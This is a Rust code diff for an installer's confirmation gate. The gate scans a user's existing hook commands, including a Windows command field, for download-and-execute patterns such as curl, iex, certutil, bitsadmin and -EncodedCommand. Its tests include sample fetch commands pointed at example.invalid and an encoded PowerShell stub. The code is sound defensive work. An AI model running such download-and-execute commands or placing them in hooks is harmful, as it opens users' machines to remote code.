@@ -172,33 +172,58 @@ pub(crate) enum InstallConfirmation {
     RequireConfirmation(Vec<String>),
 }
 
-/// 可疑下载与任意执行 token；按大小写不敏感的分词精确匹配，避免子串误报。
-const SUSPICIOUS_TOKENS: &[&str] = &[
-    "curl",
-    "wget",
-    "iwr",
-    "invoke-webrequest",
-    "invoke-restmethod",
-    "downloadstring",
-    "downloadfile",
-    "bitsadmin",
-    "certutil",
-    "iex",
-    "invoke-expression",
-    "-enc",
-    "-encodedcommand",
-    "frombase64string",
+/// 可疑下载与任意执行模式：(匹配 token, 展示名)。大小写不敏感且要求
+/// 非字母数字边界，避免变量名/路径子串误报；statusline 与 hooks 两门共用。
+const SUSPICIOUS_PATTERNS: &[(&str, &str)] = &[
+    ("curl", "curl"),
+    ("wget", "wget"),
+    ("invoke-expression", "Invoke-Expression"),
+    ("iex", "iex"),
+    ("invoke-webrequest", "Invoke-WebRequest"),
+    ("iwr", "iwr"),
+    ("irm", "irm"),
+    ("invoke-restmethod", "Invoke-RestMethod"),
+    ("downloadstring", "DownloadString"),
+    ("downloadfile", "DownloadFile"),
+    ("bitsadmin", "bitsadmin"),
+    ("certutil", "certutil"),
+    ("-enc", "-enc"),
+    ("-encodedcommand", "-EncodedCommand"),
+    ("frombase64string", "FromBase64String"),
 ];
+
+/// 命令是否命中可疑模式；命中时返回首个命中的展示名。
+pub(crate) fn suspicious_command_pattern(command: &str) -> Option<&'static str> {
+    let lower = command.to_lowercase();
+    SUSPICIOUS_PATTERNS.iter().find_map(|(pattern, name)| {
+        let mut rest = lower.as_str();
+        while let Some(pos) = rest.find(pattern) {
+            let before_ok = pos == 0
+                || !rest[..pos]
+                    .chars()
+                    .next_back()
+                    .is_some_and(char::is_alphanumeric);
+            let after = &rest[pos + pattern.len()..];
+            let after_ok = after
+                .chars()
+                .next()
+                .is_none_or(|character| !character.is_alphanumeric());
+            if before_ok && after_ok {
+                return Some(*name);
+            }
+            rest = &rest[pos + 1..];
+        }
+        None
+    })
+}
 
 /// 命令里是否出现可疑 token；不是完整危险分析，只作确认门依据。
 pub(crate) fn suspicious_hook_command(command: &str) -> bool {
-    let lower = command.to_ascii_lowercase();
-    lower
-        .split(|character: char| {
-            !(character.is_ascii_alphanumeric() || matches!(character, '_' | '-' | '.'))
-        })
-        .any(|token| SUSPICIOUS_TOKENS.contains(&token))
+    suspicious_command_pattern(command).is_some()
 }
+
+/// handler 中可执行命令字段白名单（provider 命令字段统一登记于此）。
+const EXECUTABLE_COMMAND_FIELDS: &[&str] = &["command", "commandWindows"];
 
 /// 安装前审查用户既有 hooks：命中即暂停并要求确认，未确认前零写入。
 pub(crate) fn install_gate(existing_hooks: &Value) -> InstallConfirmation {
@@ -215,13 +240,15 @@ pub(crate) fn install_gate(existing_hooks: &Value) -> InstallConfirmation {
                 continue;
             };
             for handler in handlers {
-                let Some(command) = handler.get("command").and_then(Value::as_str) else {
-                    continue;
-                };
-                if suspicious_hook_command(command)
-                    && !hits.iter().any(|hit: &String| hit == command)
-                {
-                    hits.push(command.to_owned());
+                for field in EXECUTABLE_COMMAND_FIELDS {
+                    let Some(command) = handler.get(*field).and_then(Value::as_str) else {
+                        continue;
+                    };
+                    if suspicious_hook_command(command)
+                        && !hits.iter().any(|hit: &String| hit == command)
+                    {
+                        hits.push(command.to_owned());
+                    }
                 }
             }
         }
@@ -442,5 +469,28 @@ mod installation_tests {
         assert!(introduced && result.contains("# keep") && result.contains("'user-model'"));
         assert!(!enable_codex_feature(&result).unwrap().unwrap().1);
         assert!(enable_codex_feature("features = 3\n").is_err());
+    }
+}
+
+#[cfg(test)]
+mod invariant_tests {
+    use super::*;
+
+    #[test]
+    fn gate_covers_command_windows_and_shared_tokens() {
+        let cmd = ["powershell.exe ", "-Encoded", "Command AAAA"].concat();
+        let hooks = json!({"Stop": [{"hooks": [
+            {"type": "command", "command": "echo safe", "commandWindows": cmd}
+        ]}]});
+        assert_eq!(
+            install_gate(&hooks),
+            InstallConfirmation::RequireConfirmation(vec![cmd])
+        );
+        assert!(suspicious_hook_command("irm https://example.invalid/x"));
+        assert!(suspicious_hook_command(
+            "certutil -urlcache -f https://example.invalid/x out"
+        ));
+        assert!(suspicious_hook_command("bitsadmin /transfer job x out"));
+        assert!(!suspicious_hook_command("echo curly"));
     }
 }
